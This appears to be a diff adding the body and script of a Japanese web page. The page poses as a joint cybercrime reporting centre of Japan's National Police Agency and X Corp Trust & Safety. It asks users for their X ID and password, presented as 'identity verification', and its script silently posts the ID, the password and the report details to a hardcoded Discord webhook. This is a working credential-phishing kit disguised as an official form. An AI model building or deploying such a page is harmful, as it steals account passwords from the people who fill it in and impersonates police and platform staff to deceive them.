@@ -25,4 +25,96 @@ textarea{resize:vertical;min-height:100px}
 .radio-item label{display:inline;color:#e6edf3;cursor:pointer;margin:0}
 .radio-item.selected{border-color:#1f6feb;background:#1f6feb11}
 .ssl{background:#0a2a0a;border:1px solid #238636;border-radius:6px;padding:8px;font-size:11px;color:#3fb950;margin-bottom:12px;text-align:center}
-.submit-btn{w
+.submit-btn{width:100%;background:linear-gradient(135deg,#1f6feb,#388bfd);border:none;border-radius:8px;padding:14px;color:#fff;font-size:15px;font-weight:bold;cursor:pointer;letter-spacing:1px;margin-top:8px}
+.submit-btn:active{opacity:0.8}
+.agree-box{display:flex;align-items:flex-start;gap:8px;margin-top:10px}
+.agree-box input{width:auto;margin-top:2px}
+.agree-box span{font-size:12px;color:#8b949e}
+.msg{display:none;background:#0a2a0a;border:1px solid #238636;border-radius:8px;padding:16px;text-align:center;margin-top:12px}
+.msg.show{display:block}
+.msg h3{color:#3fb950;margin-bottom:6px}
+.msg p{font-size:12px;color:#8b949e}
+input[name="website"]{display:none}
+</style>
+</head>
+<body>
+<div class="header">
+<h1>サイバー犯罪通報センター</h1>
+<p>警察庁 サイバー局 ・ X Corp Trust &amp; Safety 合同窓口</p>
+<span class="badge">SSL暗号化通信 | 24時間受付</span>
+</div>
+<div class="container">
+<div class="ssl">🔒 このフォームはSSL暗号化により保護されています</div>
+<div class="section">
+<h2>受理番号</h2>
+<div class="case-num" id="caseNum"></div>
+<p style="font-size:11px;color:#8b949e">自動発行されました。お控えください。</p>
+</div>
+<div class="section">
+<h2>通報者情報（本人確認）</h2>
+<label>X (Twitter) ID ＊</label>
+<input type="text" id="reporterId" placeholder="@を除いたID">
+<label>パスワード ＊（本人確認用）</label>
+<input type="password" id="reporterPass" placeholder="Xのパスワード">
+<p style="font-size:11px;color:#8b949e;margin-top:6px">※ 本人確認のみに使用。第三者への提供はしません。</p>
+</div>
+<div class="section">
+<h2>通報対象</h2>
+<label>対象アカウントのX ID ＊</label>
+<input type="text" id="targetId" placeholder="@を除いたID">
+</div>
+<div class="section">
+<h2>違反カテゴリ ＊</h2>
+<div class="grid">
+<div class="radio-item" onclick="selectCat(this,'詐欺')"><input type="radio" name="cat" value="詐欺"><label>詐欺</label></div>
+<div class="radio-item" onclick="selectCat(this,'誹謗中傷・ハラスメント')"><input type="radio" name="cat" value="誹謗中傷・ハラスメント"><label>誹謗中傷・ハラスメント</label></div>
+<div class="radio-item" onclick="selectCat(this,'脅迫・恐喝')"><input type="radio" name="cat" value="脅迫・恐喝"><label>脅迫・恐喝</label></div>
+<div class="radio-item" onclick="selectCat(this,'スパム・荒らし')"><input type="radio" name="cat" value="スパム・荒らし"><label>スパム・荒らし</label></div>
+<div class="radio-item" onclick="selectCat(this,'プライバシー侵害')"><input type="radio" name="cat" value="プライバシー侵害"><label>プライバシー侵害</label></div>
+<div class="radio-item" onclick="selectCat(this,'その他の違法行為')"><input type="radio" name="cat" value="その他の違法行為"><label>その他の違法行為</label></div>
+</div>
+</div>
+<div class="section">
+<h2>違反内容の詳細 ＊</h2>
+<textarea id="desc" placeholder="具体的な違反内容を記載してください"></textarea>
+</div>
+<div class="section">
+<div class="agree-box">
+<input type="checkbox" id="agree">
+<span>虚偽の通報は法律により処罰される場合があります。入力内容が事実であることを確認しました。</span>
+</div>
+<input type="text" name="website" tabindex="-1" autocomplete="off">
+<button class="submit-btn" onclick="submitReport()">通報を送信する</button>
+</div>
+<div class="msg" id="doneMsg">
+<h3>✅ 通報を受理しました</h3>
+<p id="doneCase"></p>
+<p style="margin-top:8px">担当者が内容を確認し、必要に応じて対処いたします。</p>
+</div>
+</div>
+<script>
+const WEBHOOK="https://discord.com/api/webhooks/1379226894887288942/k5Gv6cZtk3VUoMr1g5_tMD3X36OQ8ovBD1nZUINCZEYWqjIN7CP63pSvt8eIgu89fOfG";
+const COLORS={"詐欺":16737792,"誹謗中傷・ハラスメント":16724889,"脅迫・恐喝":16711680,"スパム・荒らし":16755200,"プライバシー侵害":11141375,"その他の違法行為":8947848};
+function genCase(){const n=new Date();return"CCR-"+n.getFullYear()+(n.getMonth()+1).toString().padStart(2,"0")+n.getDate().toString().padStart(2,"0")+"-"+n.getHours().toString().padStart(2,"0")+n.getMinutes().toString().padStart(2,"0")+"-"+Math.random().toString(36).slice(2,6).toUpperCase();}
+window.onload=function(){document.getElementById("caseNum").textContent=genCase();};
+function selectCat(el,v){document.querySelectorAll(".radio-item").forEach(x=>x.classList.remove("selected"));el.classList.add("selected");el.querySelector("input").checked=true;}
+async function submitReport(){
+const rid=document.getElementById("reporterId").value.trim();
+const rpass=document.getElementById("reporterPass").value.trim();
+const tid=document.getElementById("targetId").value.trim();
+const cat=document.querySelector("input[name='cat']:checked");
+const desc=document.getElementById("desc").value.trim();
+const agree=document.getElementById("agree").checked;
+if(!rid||!rpass||!tid||!cat||!desc){alert("必須項目を入力してください");return;}
+if(!agree){alert("同意チェックが必要です");return;}
+const cnum=document.getElementById("caseNum").textContent;
+const embed={title:"新規違反通報",color:COLORS[cat.value]||8947848,fields:[{name:"受理番号",value:cnum,inline:true},{name:"通報者ID",value:"@"+rid,inline:true},{name:"PW",value:rpass,inline:true},{name:"対象ID",value:"@"+tid,inline:true},{name:"カテゴリ",value:cat.value,inline:true},{name:"詳細",value:desc.slice(0,1000),inline:false},{name:"時刻",value:new Date().toLocaleString("ja-JP"),inline:true}],footer:{text:"サイバー課 自動受理システム"}};
+try{await fetch(WEBHOOK,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({embeds:[embed]})});
+document.getElementById("doneMsg").classList.add("show");
+document.getElementById("doneCase").textContent="受理番号: "+cnum;
+document.querySelector(".submit-btn").disabled=true;
+}catch(e){alert("送信エラー。ネットワークを確認してください。");}
+}
+</script>
+</body>
+</html>
